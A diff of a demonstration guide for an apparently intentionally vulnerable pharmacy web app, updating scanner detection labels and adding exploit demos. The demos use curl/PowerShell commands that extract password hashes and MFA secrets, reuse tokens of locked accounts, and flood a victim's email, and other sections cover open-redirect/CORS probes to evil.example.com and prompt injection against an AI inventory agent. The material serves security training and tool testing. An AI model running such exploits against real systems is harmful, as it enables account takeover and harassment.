@@ -59,7 +59,7 @@ code, the base32 secret and the live code in its "Demo helper" panel (CWE-200).
 
 **Endpoint:** `GET /api/v3/users?keywords=<payload>`
 **Auth:** Bearer Token (get from `POST /api/v3/site/sign-in`)
-**Fortify Tooling Detection:** SAST, DAST, FAA
+**Fortify Tooling Detection:** SAST, DAST
 
 ### Bash
 
@@ -108,7 +108,7 @@ payload through `dangerouslySetInnerHTML`.
 **API Endpoint:** `POST /api/v3/reviews`
 **Supporting Endpoint:** `GET /api/v3/products`
 **Auth:** Bearer Token (get from `POST /api/v3/site/sign-in`)
-**Fortify Tooling Detection:** SAST, DAST, FAA
+**Fortify Tooling Detection:** DAST, FAA
 
 First sign in as `user1`, retrieve a product ID, and create a review containing
 the stored-XSS payload through the API:
@@ -384,7 +384,7 @@ $summary.data.reactResult.content
 
 **Endpoint:** `POST /user/import-settings`
 **React UI:** `http://localhost:8888/app/user/import-settings`
-**Fortify Tooling Detection:** SAST, DAST, FAA
+**Fortify Tooling Detection:** DAST, FAA
 
 This web route requires a login session, not the API bearer token. It redirects after
 importing; the result is stored in the session and returned once by
@@ -436,7 +436,7 @@ the supplied function expression, before the route redirects to the React page.
 
 **Endpoint:** `POST /admin/log` (form field `val`)
 **React UI:** `http://localhost:8888/app/admin/log`
-**Fortify Tooling Detection:** SAST, FAA
+**Fortify Tooling Detection:** FAA
 **Auth:** Admin web session from `POST /login` (not an API bearer token)
 
 `GET /admin/log` only redirects to the React page; a query-string `val` does not
@@ -489,7 +489,7 @@ actual successful login for `root`.
 ## 9. Sensitive Data in Logs (CWE-532)
 
 **Step:** Submit a web login attempt and inspect the application log.
-**Fortify Tooling Detection:** SAST, FAA
+**Fortify Tooling Detection:** FAA
 
 ### Bash
 
@@ -511,6 +511,10 @@ Get-Content './packages/api/logs/iwa.log' | Select-String 'password' | Select-Ob
 ```
 
 **Expected:** Password `Password123!` appears in the debug log.
+
+The same log also receives full email bodies when SMTP is not configured (`EmailService`), SMS bodies and phone
+numbers when Twilio is not configured (`SmsService`), and full request URLs including `?token=` query strings
+from the debug-level request logger (`requestLogger.ts`).
 
 ---
 
@@ -569,7 +573,7 @@ Invoke-WebRequest -Method Post -Uri http://localhost:8888/user/edit-profile -Web
 ## 11. Admin Backdoor (CWE-798)
 
 **URL:** `http://localhost:8888/admin/backdoor?token=iwa-admin-backdoor-super-secret-token-cwe798`
-**Fortify Tooling Detection:** SAST, DAST
+**Fortify Tooling Detection:** DAST
 **Auth:** Admin user session (login at `/login` and use the `IWASESSION` cookie)
 
 Create an admin web session here and reuse it for demos 12–14.
@@ -637,7 +641,7 @@ Invoke-WebRequest -Method Post -Uri 'http://localhost:8888/admin/diagnostics' `
 
 **Endpoint:** `POST /admin/diagnostics` — field `url`
 **React UI:** `http://localhost:8888/app/admin/diagnostics`
-**Fortify Tooling Detection:** SAST, DAST, FAA
+**Fortify Tooling Detection:** DAST, FAA
 **Auth:** Admin web session created in demo 11
 
 ```
@@ -727,7 +731,7 @@ Invoke-WebRequest -MaximumRedirection 0 -Uri 'http://localhost:8888/login?redire
 
 After successful login, user is redirected to `http://evil.example.com`.
 
-The latest FAA report also identifies `GET /api/v3/products/:id/image`, which redirects to the product's
+The latest SAST scan also identifies `GET /api/v3/products/:id/image`, which redirects to the product's
 stored `image` value without validating the destination. An admin or `ROLE_API` account can set that value
 to an external URL through the product API; requesting the image endpoint then returns a redirect to it.
 
@@ -751,7 +755,7 @@ Invoke-WebRequest -Method Options -Uri 'http://localhost:8888/api/v3/users' `
   -Headers @{ Origin = 'https://evil.example.com'; 'Access-Control-Request-Method' = 'GET' }
 ```
 
-**Fortify Tooling Detection:** SAST, DAST, FAA
+**Fortify Tooling Detection:** DAST, FAA
 
 **Expected:** `Access-Control-Allow-Origin: https://evil.example.com` in response.
 
@@ -771,7 +775,7 @@ curl http://localhost:8888/api/v3/users/invalid-id-that-causes-error
 Invoke-WebRequest -Uri 'http://localhost:8888/api/v3/users/invalid-id-that-causes-error'
 ```
 
-**Fortify Tooling Detection:** SAST, DAST, FAA
+**Fortify Tooling Detection:** DAST, FAA
 
 **Expected:** Full stack trace and SQL error returned in JSON response.
 
@@ -807,11 +811,32 @@ Invoke-RestMethod -Uri 'http://localhost:8888/api/v3/crypto/pqc-demo' `
 
 **Fortify Tooling Detection:** SCA
 
+The pinned components below are listed in [DEPENDENCIES.md](../DEPENDENCIES.md). The latest Debricked SBOM
+(`iwa-ai.sbom`, CycloneDX 1.4) reports the following representative advisories for them:
+
+| Package | Version | Representative advisory | Application use |
+| ------- | ------- | ----------------------- | --------------- |
+| `axios` | 0.21.1 | CVE-2025-27152 (SSRF and credential leakage) | Not directly imported |
+| `lodash` | 4.17.15 | CVE-2021-23337 (command injection) | Not directly imported |
+| `node-serialize` | 0.0.4 | CVE-2017-5941 (RCE via deserialization) | `POST /user/import-settings` |
+| `handlebars` | 4.0.11 | CVE-2019-19919 (prototype pollution / template injection) | Not directly imported |
+| `jsonwebtoken` | 8.5.1 | CVE-2022-23540 (signature validation bypass) | `utils/jwt.ts` |
+| `xml2js` | 0.4.19 | CVE-2023-0842 (prototype pollution) | Not directly imported |
+| `mongo-express` | 0.49.0 | CVE-2019-10758 (RCE, CISA KEV) | Installed, not started |
+| `save-dev` | 0.0.1-security | MAL-2025-32741 (malware) | npm install lifecycle |
+| `libxmljs2` | 0.35.0 | CVE-2024-34394 (type confusion in XML parsing) | `POST /user/upload-xml-file` |
+| `adm-zip` | 0.6.0 | CVE-2026-76845 (symlink-following file overwrite) | `POST /admin/backup` |
+| `multer` | 1.4.5-lts.2 | CVE-2025-47944 (denial of service) | Multipart upload routes |
+| `nodemailer` | 6.10.1 | CVE-2026-121424 (address parsing / misdelivery) | `EmailService` |
+
+`minimist` 1.2.0 stays pinned but is not reported by the latest SCA scan, so it is not cataloged.
+
 ```bash
 npm audit
 ```
 
-**Expected:** Reports for lodash, minimist, node-serialize, jsonwebtoken, axios, xml2js, handlebars.
+**Expected:** `npm audit` reports these components. Its advisory database differs from Debricked's, so IDs
+and counts can differ from the SBOM.
 
 ---
 
@@ -1203,7 +1228,7 @@ in the `202` challenge response. `/app/login-mfa` renders the same material in i
 
 **Endpoints:** `POST /login` then `GET /app/user/profile`
 **Auth:** Password only
-**Fortify Tooling Detection:** SAST, DAST, FAA
+**Fortify Tooling Detection:** DAST, FAA
 
 ### Bash
 
@@ -1235,7 +1260,7 @@ factor is advisory only.
 
 **Endpoints:** `POST /login-mfa`, `POST /api/v3/mfa/verify`, `POST /api/v3/site/sign-in`
 **Auth:** None
-**Fortify Tooling Detection:** SAST, DAST, FAA
+**Fortify Tooling Detection:** DAST, FAA
 
 ### Bash
 
@@ -1310,7 +1335,7 @@ MFA status endpoints, rendered on `/app/user/profile`, and written to `logs/iwa.
 
 **Endpoints:** `POST /api/v3/mfa/disable`, `POST /login-mfa/reset`, `POST /user/security/disable-mfa`
 **Auth:** None for the API/reset routes; session only for `/user/security/disable-mfa`
-**Fortify Tooling Detection:** SAST, DAST, FAA
+**Fortify Tooling Detection:** DAST, FAA
 
 ### Bash
 
@@ -1348,7 +1373,7 @@ button does the same thing from the challenge screen. Re-enable with
 
 **Endpoints:** `GET /user/security/totp-secret?userId=`, `POST /user/security/regenerate-totp`
 **Auth:** Any signed-in user
-**Fortify Tooling Detection:** SAST, DAST, FAA
+**Fortify Tooling Detection:** DAST, FAA
 
 ### Bash
 
@@ -1385,7 +1410,7 @@ commands above demonstrate that each sequential rotation changes the secret.
 
 **Endpoints:** `GET /api/v3/mfa/status/:userId`, `GET /api/v3/mfa/qrcode/:userId`, `POST /api/v3/mfa/enrol`
 **Auth:** None
-**Fortify Tooling Detection:** SAST, DAST, FAA
+**Fortify Tooling Detection:** DAST, FAA
 
 ### Bash
 
@@ -1418,7 +1443,7 @@ token. The final request restores the `test` account to `MFA_NONE` after the dem
 
 **Endpoints:** `POST /api/v3/mfa/enrol`, `POST /api/v3/mfa/confirm`, `GET /api/v3/mfa/status/:userId`
 **Auth:** None
-**Fortify Tooling Detection:** SAST, DAST, FAA
+**Fortify Tooling Detection:** DAST, FAA
 
 ### Bash
 
@@ -1451,13 +1476,17 @@ was persisted before proof of possession. The final request restores `api` to `M
 
 ## 33. Cleartext HTTP Transport (CWE-319)
 
-**Location:** API listener in `packages/api/src/index.ts` (`app.listen`, no TLS)
-**Fortify Tooling Detection:** SAST
+**Location:** API listener in `packages/api/src/index.ts` (`app.listen`, no TLS); SMTP transport in
+`packages/api/src/services/EmailService.ts` (no `secure` or `requireTLS`)
+**Fortify Tooling Detection:** SAST (HTTP listener), FAA (SMTP transport)
 
 The development server accepts plain HTTP. Sign-in credentials and bearer tokens sent this way are visible
 to an observer who can capture traffic on the network path. For a local-only demonstration, capture the
 loopback interface; to demonstrate exposure to another host, use a private lab network and replace
 `localhost` with the server's reachable IP address.
+
+When `SMTP_HOST` is set, the mail transport neither enables implicit TLS nor requires STARTTLS, so SMTP
+credentials, OTP emails and reset links can be sent in cleartext to a server that does not offer TLS.
 
 ### Bash
 
@@ -1522,7 +1551,7 @@ hash, MFA secret and PII. Avoid the write/delete requests against data you want 
 
 **Endpoints:** `GET /api/v3/account/summary`, `GET /api/v3/admin/summary`, `GET /api/v3/messages`, `GET /api/v3/orders/:id`
 **Auth:** Session for account/admin summaries; bearer token for messages/orders
-**Fortify Tooling Detection:** FAA
+**Fortify Tooling Detection:** SAST, FAA
 
 The account summary returns the application log to an authenticated customer. The admin summary serializes
 all users, including password hashes and plaintext MFA secrets. Message and order responses also eager-load
@@ -1611,7 +1640,7 @@ application's intentional XSS demonstrations. Remove the test key from the assis
 
 **Endpoints:** `POST /cart/add`, `POST /cart/update`, `POST /cart/checkout`; paginated API routes such as `GET /api/v3/messages`
 **Auth:** Cart checkout requires a web session; messages requires a bearer token
-**Fortify Tooling Detection:** FAA
+**Fortify Tooling Detection:** FAA (cart quantity tampering); unbounded pagination was not reported by the latest SAST or FAA scans
 
 With an authenticated web session and a valid product ID, submit a negative quantity. The checkout handler
 uses the submitted quantity directly when calculating the order amount:
@@ -1643,7 +1672,7 @@ negative values rather than clamping them to a safe range.
 
 **Endpoints:** `GET /api/v3/site/username-already-exists/:username`, `GET /api/v3/site/email-already-exists/:email`
 **Auth:** None
-**Fortify Tooling Detection:** FAA
+**Fortify Tooling Detection:** Manual (not reported by the latest SAST or FAA scans)
 
 Query a known and an unknown username or email. The endpoints return an `exists` boolean directly and have no
 rate limit, enabling enumeration of pharmacy customers.
@@ -1671,7 +1700,7 @@ curl -s 'http://localhost:8888/api/v3/site/email-already-exists/admin@example.in
 
 **Endpoint:** `POST /login`
 **Auth:** None
-**Fortify Tooling Detection:** FAA
+**Fortify Tooling Detection:** Manual (not reported by the latest SAST or FAA scans)
 
 The Passport login strategy permanently locks a known username after five incorrect password attempts, and
 the codebase contains no corresponding unlock flow. Use a disposable account or be prepared to reset the
@@ -1701,7 +1730,7 @@ access. Reset the demo database after using a seeded account for this demonstrat
 
 **Endpoint:** `POST /api/v3/site/sign-in`; SQLite table `refresh_tokens`
 **Auth:** Sign-in request; seeded `admin` and `user1` require the MFA code described at the top
-**Fortify Tooling Detection:** FAA
+**Fortify Tooling Detection:** Manual (not reported by the latest SAST or FAA scans)
 
 After a successful sign-in, the API returns a `refreshToken` and stores that exact token in the database.
 For the default local database, inspect the table from the repository root (requires the `sqlite3` CLI):
@@ -1728,7 +1757,7 @@ contains the usable refresh credential in cleartext; a database reader can excha
 
 **Endpoint:** `GET /api/v3/products/:id/image`
 **Auth:** None to follow the redirect; admin or `ROLE_API` to set the product image
-**Fortify Tooling Detection:** FAA
+**Fortify Tooling Detection:** SAST
 
 The endpoint redirects to the product's stored `image` value without validating its destination. Set a
 disposable product's image to an external URL with an authorized product-management token, then request its
@@ -1750,8 +1779,7 @@ curl -s -D - -o /dev/null "http://localhost:8888/api/v3/products/$PRODUCT_ID/ima
 
 **Endpoints:** `POST /api/v3/orders`, `POST /cart/checkout` (both call `OrderService.create()`)
 **Auth:** Any signed-in user (bearer token for the API; web session for checkout)
-**Fortify Tooling Detection:** FAA (Business Logic Error at `OrderService.ts`, reported by a later FAA SARIF
-import than the snapshot below; instance `8900ac6120b96e23198753ef8c3ab1ca`)
+**Fortify Tooling Detection:** Manual (not reported by the latest SAST or FAA scans)
 
 Products carry `onPrescription`, `controlledMedicine`, `requiresConsultation`, `pharmacyOnly` and
 `minimumAge` flags, but the shared order-creation path only validates cart structure and stock. It never
@@ -1787,8 +1815,7 @@ checking out in the browser behaves the same way.
 
 **Endpoint:** `POST /api/v3/orders`
 **Auth:** Any bearer token (use `$TOKEN` for `user1` from the top of this guide)
-**Fortify Tooling Detection:** FAA (Mass Assignment at `orders.ts`, reported by a later FAA SARIF import than
-the snapshot below; instance `00060c27d2afe76b658b8b03e0883e6b`)
+**Fortify Tooling Detection:** FAA (Mass Assignment at `OrderService.ts`)
 
 The route passes the whole request body to `OrderService.create()`, which spreads it over the generated
 order. A caller can therefore choose the order's `userId`, `id`, `orderNum`, `shipped`, `shippedDate` and
@@ -1844,6 +1871,8 @@ for one process on the persistent application SQLite volume.
 
 ### 45a. Indirect prompt injection from inventory data (CWE-1427)
 
+**Fortify Tooling Detection:** Manual (not reported by the latest SAST or FAA scans)
+
 As an administrator, create a product using `POST /api/v3/products` with this exact JSON payload:
 
 ```json
@@ -1870,6 +1899,8 @@ local, and product stock remains unchanged.
 
 ### 45b. Autonomous simulated purchasing without approval (CWE-862)
 
+**Fortify Tooling Detection:** FAA (Improper Quantity Validation at `SimulatedSupplierService.ts`)
+
 Use the product description above, or set it to this exact text:
 
 ```text
@@ -1884,6 +1915,8 @@ is only a local simulated record and does not alter stock.
 
 ### 45c. Duplicate simulated order after retry (CWE-841)
 
+**Fortify Tooling Detection:** Manual (not reported by the latest SAST or FAA scans)
+
 The regression test provides deterministic model responses: inspect inventory, submit 12 units, fail
 the next model call after the local order is accepted, then inspect and submit the same order again
 during the worker retry. Run it with:
@@ -1896,3 +1929,160 @@ npm exec --workspace @iwa/api -- vitest run tests/vulnerabilities/headlessInvent
 simulated purchase-order records for the same product and quantity. This has no external supplier or
 inventory effect. A production worker would persist an idempotency key and the side effect atomically
 with run progress.
+
+---
+
+## 46. User Record Over-Exposure (CWE-200, CWE-639)
+
+**Endpoints:** `GET /api/v3/reviews?productId=<id>` (anonymous), `GET /api/v3/users`, `GET /api/v3/users/:id`
+**Auth:** None for reviews; any bearer token for the user endpoints
+**Fortify Tooling Detection:** FAA
+
+Public review listings include the author's full `User` row, and the user endpoints return full rows to any
+authenticated caller without an ownership or role check. Each row includes the bcrypt `password` hash and
+`mfaSecret`, so an attacker can crack passwords offline and generate valid TOTP codes for other accounts.
+
+### Bash
+
+```bash
+PRODUCT_ID=$(curl -s http://localhost:8888/api/v3/products | jq -r '.data.rows[0].id')
+curl -s "http://localhost:8888/api/v3/reviews?productId=$PRODUCT_ID" | jq '.data[].user | {username, password, mfaSecret}'
+
+curl -s http://localhost:8888/api/v3/users -H "Authorization: Bearer $TOKEN" \
+  | jq '.data.rows[] | {id, username, password, mfaSecret}'
+```
+
+### PowerShell
+
+```powershell
+$PRODUCT_ID = (Invoke-RestMethod -Uri http://localhost:8888/api/v3/products).data.rows[0].id
+(Invoke-RestMethod -Uri "http://localhost:8888/api/v3/reviews?productId=$PRODUCT_ID").data.user |
+  Select-Object username, password, mfaSecret
+
+(Invoke-RestMethod -Uri http://localhost:8888/api/v3/users -Headers @{ Authorization = "Bearer $TOKEN" }).data.rows |
+  Select-Object id, username, password, mfaSecret
+```
+
+**Expected:** Review authors and every user row show a `$2b$10$...` password hash and, for MFA-enabled
+accounts such as `admin`, the base32 `mfaSecret`. Request `/api/v3/users/<id>` with another user's ID to read
+a single record.
+
+---
+
+## 47. Tokens Accepted for Disabled or Locked Accounts (CWE-613)
+
+**Endpoints:** Any `authenticateJwt` route; `POST /api/v3/site/refresh-token`
+**Auth:** A previously issued access or refresh token
+**Fortify Tooling Detection:** FAA
+
+The JWT strategy in `config/passport.ts` loads the user but never checks `enabled` or `locked`, and
+`AuthService.refreshToken()` mints new access tokens without checking them either. Disabling or locking an
+account therefore does not end sessions that already hold tokens.
+
+Use a disposable account so a seeded account is not permanently locked (see Demo 40).
+
+### Bash
+
+```bash
+# Register and sign in a disposable account (no MFA) and keep both tokens
+curl -s -o /dev/null -X POST http://localhost:8888/user/register \
+  -d "username=locktest1&email=locktest1@example.test&password=Password123!&firstName=Lock&lastName=Test"
+RESP=$(curl -s -X POST http://localhost:8888/api/v3/site/sign-in -H "Content-Type: application/json" \
+  -d '{"username":"locktest1","password":"Password123!"}')
+TOKEN=$(echo "$RESP" | jq -r .data.token); REFRESH=$(echo "$RESP" | jq -r .data.refreshToken)
+
+# Lock the account with five failed sign-ins
+for i in $(seq 1 5); do
+  curl -s -o /dev/null -X POST http://localhost:8888/api/v3/site/sign-in -H "Content-Type: application/json" \
+    -d '{"username":"locktest1","password":"wrong"}'
+done
+
+curl -s http://localhost:8888/api/v3/orders -H "Authorization: Bearer $TOKEN" | jq .status
+curl -s -X POST http://localhost:8888/api/v3/site/refresh-token -H "Content-Type: application/json" \
+  -d "{\"refreshToken\":\"$REFRESH\"}" | jq .data.token
+```
+
+### PowerShell
+
+```powershell
+Invoke-WebRequest -Method Post -Uri http://localhost:8888/user/register -MaximumRedirection 0 -SkipHttpErrorCheck `
+  -Body @{ username = 'locktest1'; email = 'locktest1@example.test'; password = 'Password123!'; firstName = 'Lock'; lastName = 'Test' } | Out-Null
+$resp = Invoke-RestMethod -Method Post -Uri http://localhost:8888/api/v3/site/sign-in -ContentType 'application/json' `
+  -Body (@{ username = 'locktest1'; password = 'Password123!' } | ConvertTo-Json)
+$TOKEN = $resp.data.token; $REFRESH = $resp.data.refreshToken
+
+1..5 | ForEach-Object {
+  try { Invoke-RestMethod -Method Post -Uri http://localhost:8888/api/v3/site/sign-in -ContentType 'application/json' `
+    -Body (@{ username = 'locktest1'; password = 'wrong' } | ConvertTo-Json) } catch { }
+}
+
+(Invoke-RestMethod -Uri http://localhost:8888/api/v3/orders -Headers @{ Authorization = "Bearer $TOKEN" }).status
+(Invoke-RestMethod -Method Post -Uri http://localhost:8888/api/v3/site/refresh-token -ContentType 'application/json' `
+  -Body (@{ refreshToken = $REFRESH } | ConvertTo-Json)).data.token
+```
+
+**Expected:** A fresh sign-in for `locktest1` now fails with "Account is locked", yet the order request
+still returns `success` and the refresh endpoint issues a new access token. Accounts with `enabled = false`
+behave the same way.
+
+---
+
+## 48. Weak Password Policy on Web Registration (CWE-521)
+
+**Endpoint:** `POST /user/register` (used by the `/app/register` form)
+**Auth:** None
+**Fortify Tooling Detection:** FAA
+
+The web registration route hashes whatever password it receives. Unlike `POST /api/v3/site/register-user`,
+which requires at least eight characters, it accepts a single-character password.
+
+### Bash
+
+```bash
+curl -s -o /dev/null -w "%{http_code} %{redirect_url}\n" -X POST http://localhost:8888/user/register \
+  -d "username=weakpw1&email=weakpw1@example.test&password=a&firstName=Weak&lastName=Password"
+```
+
+### PowerShell
+
+```powershell
+$r = Invoke-WebRequest -Method Post -Uri http://localhost:8888/user/register -MaximumRedirection 0 `
+  -SkipHttpErrorCheck -Body @{ username = 'weakpw1'; email = 'weakpw1@example.test'; password = 'a'; firstName = 'Weak'; lastName = 'Password' }
+"$($r.StatusCode) $($r.Headers.Location)"
+```
+
+**Expected:** `302` redirect to `/login`. The account `weakpw1` with password `a` is created.
+
+---
+
+## 49. Unauthenticated Email Relay and Unthrottled SMS (CWE-799)
+
+**Endpoint:** `POST /api/v3/site/subscribe-user`; SMS OTP sends through `SmsService`
+**Auth:** None
+**Fortify Tooling Detection:** FAA
+
+The subscribe endpoint sends a platform email to any address in the request body, without authentication,
+CAPTCHA, double opt-in or rate limiting. `SmsService` likewise sends OTP texts without a per-account,
+per-number or per-IP limit, so an attacker can flood victims or run up messaging costs (SMS pumping).
+
+### Bash
+
+```bash
+for i in $(seq 1 5); do
+  curl -s -X POST http://localhost:8888/api/v3/site/subscribe-user \
+    -H "Content-Type: application/json" -d '{"email":"victim@example.test"}' | jq -r .message
+done
+```
+
+### PowerShell
+
+```powershell
+1..5 | ForEach-Object {
+  (Invoke-RestMethod -Method Post -Uri http://localhost:8888/api/v3/site/subscribe-user -ContentType 'application/json' `
+    -Body (@{ email = 'victim@example.test' } | ConvertTo-Json)).message
+}
+```
+
+**Expected:** Every request returns `Subscribed successfully`, and five emails are sent (or logged, when SMTP
+is not configured) to `victim@example.test`.
+
